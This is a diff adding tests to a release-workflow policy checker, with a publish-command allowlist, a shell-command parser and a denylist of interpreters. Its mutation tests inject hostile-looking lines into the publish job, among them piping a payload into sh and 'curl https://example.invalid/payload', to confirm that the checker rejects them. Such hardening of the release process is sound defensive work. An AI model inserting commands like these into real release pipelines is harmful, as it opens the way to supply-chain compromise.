@@ -7,6 +7,23 @@ import { ASSET_NAMES, SKILL_NAMES } from "./distribution-contract.mjs";
 const root = path.resolve(import.meta.dirname, "../..");
 const pinnedAction =
   /uses:\s+[A-Za-z0-9_.-]+\/[A-Za-z0-9_.-]+@[a-f0-9]{40}(?:\s+#.*)?$/u;
+const PUBLISH_COMMAND_ALLOWLIST = new Set([
+  ".",
+  "basename",
+  "cat",
+  "cd",
+  "cmp",
+  "echo",
+  "exit",
+  "find",
+  "gh",
+  "printf",
+  "read",
+  "set",
+  "sha256sum",
+  "sort",
+  "test",
+]);
 
 function jobSource(source, name) {
   const jobs = source.indexOf("\njobs:\n");
@@ -69,6 +86,99 @@ function assertProjectPnpmActivation(job) {
   );
 }
 
+function workflowRunBlocks(job) {
+  const lines = job.split("\n");
+  const blocks = [];
+  for (let index = 0; index < lines.length; index += 1) {
+    const scalar = /^(\s*)(?:-\s+)?run:\s+([^|>].*)$/u.exec(lines[index]);
+    if (scalar !== null) {
+      blocks.push(scalar[2]);
+      continue;
+    }
+    const match = /^(\s*)(?:-\s+)?run:\s*([|>])[-+]?\s*$/u.exec(lines[index]);
+    if (match === null) continue;
+    const indentation = match[1].length;
+    const body = [];
+    for (index += 1; index < lines.length; index += 1) {
+      const line = lines[index];
+      if (line.trim() !== "" && line.search(/\S/u) <= indentation) {
+        index -= 1;
+        break;
+      }
+      body.push(line.slice(Math.min(line.length, indentation + 2)));
+    }
+    blocks.push(body.join(match[2] === ">" ? " " : "\n"));
+  }
+  return blocks;
+}
+
+function commandsInShellBlock(block) {
+  const normalized = block.replace(/\\\r?\n/gu, " ");
+  let quote;
+  let escaped = false;
+  const masked = [...normalized]
+    .map((character) => {
+      if (escaped) {
+        escaped = false;
+        return quote === undefined ? character : " ";
+      }
+      if (quote === '"' && character === "\\") {
+        escaped = true;
+        return " ";
+      }
+      if (character === "'" || character === '"') {
+        if (quote === undefined) quote = character;
+        else if (quote === character) quote = undefined;
+        return " ";
+      }
+      return quote === undefined || character === "\n" ? character : " ";
+    })
+    .join("");
+  const commands = [];
+  const commandPosition =
+    /(?:^|\n|[;|&()]|\bthen\b|\bdo\b)\s*(?:(?:if|while|until|!)\s+)?(?:(?:[A-Za-z_][A-Za-z0-9_]*=(?:"[^"]*"|'[^']*'|[^\s;|&()]+))\s+)*([.]|[A-Za-z_][A-Za-z0-9_.-]*)/gmu;
+  for (const match of masked.matchAll(commandPosition)) {
+    const commandOffset = match.index + match[0].lastIndexOf(match[1]);
+    if (masked[commandOffset + match[1].length] === "=") continue;
+    if (!["done", "else", "fi", "then", "do"].includes(match[1]))
+      commands.push(match[1]);
+  }
+  return commands;
+}
+
+function assertPublishRunIsolation(job) {
+  const blocks = workflowRunBlocks(job);
+  assert.ok(blocks.length > 0, "publish must contain auditable run blocks");
+  for (const block of blocks) {
+    assert.doesNotMatch(
+      block.replace(/\\\r?\n/gu, " "),
+      /(?:^|[\s;|&(`])(?:bash|bun|node|npm|npx|pnpm|python[0-9.]*|sh)\b/u,
+      "publish run blocks must not invoke script or runtime interpreters",
+    );
+    assert.doesNotMatch(
+      block,
+      /(?:^|[\s'"/])(?:apps|packages|scripts|skills)\//u,
+      "publish run blocks must not execute or inspect repository code",
+    );
+    for (const command of commandsInShellBlock(block)) {
+      assert.ok(
+        PUBLISH_COMMAND_ALLOWLIST.has(command),
+        `publish command is outside the allowlist: ${command}`,
+      );
+    }
+  }
+}
+
+function injectIntoFirstPublishRun(source, command) {
+  const publishOffset = source.indexOf("\n  publish:\n");
+  assert.notEqual(publishOffset, -1);
+  const marker = "          set -eu\n";
+  const markerOffset = source.indexOf(marker, publishOffset);
+  assert.notEqual(markerOffset, -1);
+  const insertAt = markerOffset + marker.length;
+  return `${source.slice(0, insertAt)}${command}${source.slice(insertAt)}`;
+}
+
 export function assertCiPolicy(source) {
   assert.match(
     source,
@@ -96,6 +206,10 @@ export function assertCiPolicy(source) {
   assert.match(source, /pnpm run ci/);
   assert.match(source, /pnpm release:package/);
   assert.match(source, /pnpm release:verify/);
+  assert.match(
+    packageJob,
+    /pnpm release:candidate:smoke --assets release-assets/u,
+  );
   assertCheckoutDoesNotPersistCredentials(source);
   assertPinnedActions(source);
 }
@@ -121,7 +235,8 @@ export function assertReleasePolicy(source) {
     publish,
     /needs: \[verify-and-package, install-smoke, upgrade-smoke\]/,
   );
-  assert.doesNotMatch(publish, /actions\/checkout|\b(?:node|pnpm)\b/);
+  assert.doesNotMatch(publish, /actions\/checkout/);
+  assertPublishRunIsolation(publish);
   assert.doesNotMatch(publish, /OPENPAGE_INSTALLER_ASSET[^\n]*\s--/);
   assert.match(publish, /release already exists|already exists; refusing/);
   assert.match(publish, /-F draft=true/);
@@ -254,6 +369,16 @@ export function assertBootstrapUpgradeScript(source) {
   );
 }
 
+function assertCandidateCliSmoke(source) {
+  assert.match(source, /verifyArchive\(\{/u);
+  assert.match(source, /product: "cli"/u);
+  assert.match(source, /await rename\(/u);
+  assert.match(source, /execFileAsync\(page, \["--version"\]/u);
+  assert.match(source, /execFileAsync\(page, \["--help"\]/u);
+  assert.match(source, /timeout: 10_000/u);
+  assert.match(source, /maxBuffer: 1024 \* 1024/u);
+}
+
 test("CI runs only read-only pull request and main gates", async () => {
   assertCiPolicy(
     await readFile(path.join(root, ".github/workflows/ci.yml"), "utf8"),
@@ -275,6 +400,20 @@ test("bootstrap workflow test upgrades its materialized state through the fixed-
   );
 });
 
+test("candidate CLI smoke executes the verified relocated asset with bounded subprocesses", async () => {
+  const source = await readFile(
+    path.join(root, "scripts/release/candidate-cli-smoke.mjs"),
+    "utf8",
+  );
+  assertCandidateCliSmoke(source);
+  assert.throws(() =>
+    assertCandidateCliSmoke(source.replace("timeout: 10_000", "timeout: 0")),
+  );
+  assert.throws(() =>
+    assertCandidateCliSmoke(source.replace('["--help"]', '["--version"]')),
+  );
+});
+
 test("policy rejects write access outside publish", async () => {
   const source = await readFile(
     path.join(root, ".github/workflows/release.yml"),
@@ -283,6 +422,37 @@ test("policy rejects write access outside publish", async () => {
   const mutation = source.replace(
     "  verify-and-package:\n",
     "  verify-and-package:\n    permissions:\n      contents: write\n",
+  );
+  assert.throws(() => assertReleasePolicy(mutation));
+});
+
+test("policy rejects multiline interpreters and repository code in publish run blocks", async () => {
+  const source = await readFile(
+    path.join(root, ".github/workflows/release.yml"),
+    "utf8",
+  );
+  for (const dangerous of [
+    "          sh \\\n            scripts/release/publish-helper.sh\n",
+    "          bash <<'SCRIPT'\n          printf 'unreviewed'\n          SCRIPT\n",
+    "          printf '%s\\n' payload | \\\n            sh\n",
+    "          node \\\n            packages/contracts/dist/main.js\n",
+    '          test "$(bash /tmp/unreviewed)" = safe\n',
+    "      - run: node scripts/release/publish-helper.mjs\n",
+  ]) {
+    const mutation = injectIntoFirstPublishRun(source, dangerous);
+    assert.notEqual(mutation, source);
+    assert.throws(() => assertReleasePolicy(mutation));
+  }
+});
+
+test("policy rejects an unapproved publish executable even without repository paths", async () => {
+  const source = await readFile(
+    path.join(root, ".github/workflows/release.yml"),
+    "utf8",
+  );
+  const mutation = injectIntoFirstPublishRun(
+    source,
+    "          curl https://example.invalid/payload\n",
   );
   assert.throws(() => assertReleasePolicy(mutation));
 });
